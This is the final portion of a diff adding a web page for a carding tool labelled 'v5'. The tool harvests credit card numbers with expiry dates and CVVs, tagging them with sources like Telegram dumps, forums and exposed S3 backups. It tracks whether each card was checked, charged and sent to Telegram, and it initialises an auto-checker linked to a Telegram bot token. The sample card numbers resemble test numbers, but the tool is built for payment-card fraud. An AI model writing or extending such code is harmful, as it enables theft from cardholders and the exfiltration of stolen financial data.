+        {number:'4400660000000001',expiry:'04-2028',cvv:'321',bin:getBin('440066'),source:'tg_dumps:chan43'},
+        {number:'4000056655665556',expiry:'08-2026',cvv:'654',bin:getBin('400005'),source:'forums:webdev'},
+        {number:'4242424242424242',expiry:'02-2029',cvv:'999',bin:getBin('424242'),source:'s3_buckets:app-backup'},
+    ];
+    demos.forEach(d=>{
+        const card={...d,id:'c_'+Math.random().toString(36).slice(2,9),masked:d.number.slice(0,6)+'******'+d.number.slice(-4),checked:false,charged:false,chargeResult:null,chargeAmount:0,chargeResponse:'',sentToTG:false,harvestedAt:new Date().toISOString()};
+        harvestedCards.push(card);
+        cardSet.add(card.number);
+    });
+    updateStats();
+    renderHarvestTable();
+    startAutoChecker();
+    log('v5 initialized — Auto-Check + Telegram Live pipeline active.','info');
+    log('Demo cards loaded. Set TG credentials → hit HARVEST or Check All.','info');
+}
+
+init();
+
+// Monitor TG input changes
+document.getElementById('tgToken').addEventListener('input',()=>{
+    const t=document.getElementById('tgToken').value.trim();
+    const c=document.getElementById('tgChatId').value.trim();
+    if(t&&c){
+        document.getElementById('tgDot').style.background='var(--orange)';
+        document.getElementById('tgStatus').textContent='TG: Ready';
+    }
+});
+document.getElementById('tgChatId').addEventListener('input',()=>{
+    const t=document.getElementById('tgToken').value.trim();
+    const c=document.getElementById('tgChatId').value.trim();
+    if(t&&c){
+        document.getElementById('tgDot').style.background='var(--orange)';
+        document.getElementById('tgStatus').textContent='TG: Ready';
+    }
+});
+</script>
+</body>
+</html>
